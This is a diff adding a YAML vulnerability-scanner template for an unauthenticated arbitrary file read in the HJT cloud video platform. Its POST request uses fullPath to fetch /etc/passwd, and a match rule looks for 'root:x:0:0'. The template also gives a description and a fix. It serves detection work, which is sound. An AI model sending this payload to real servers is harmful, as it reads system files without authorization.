@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-hjt-filedownload-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/fileDownload?action=downloadBackupFile'
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: 'fullPath=%2Fetc%2Fpasswd'
+    AdditionalParams: ''
+    Remark: fullPath 参数未过滤，直接下载服务器任意文件
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 会捷通
+Lang: [java]
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 会捷通云视讯 fileDownload 任意文件读取
+    Description: |
+      会捷通云视讯平台 /fileDownload?action=downloadBackupFile 接口的 fullPath 参数
+      未做路径校验，未授权即可下载服务器任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，误报率低。
+      已知边界：Linux 部署可验证。
+    Solution: |
+      对 fullPath 参数做白名单校验；下载接口加鉴权。
+  en:
+    Name: HJT Cloud Video fileDownload Arbitrary File Read
+    Description: |
+      The fullPath parameter of /fileDownload?action=downloadBackupFile in the HJT cloud video
+      platform lacks path validation, allowing unauthenticated downloads of arbitrary files.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response.
+      Known limits: verified for Linux deployments.
+    Solution: |
+      Whitelist fullPath; authenticate the download endpoint.
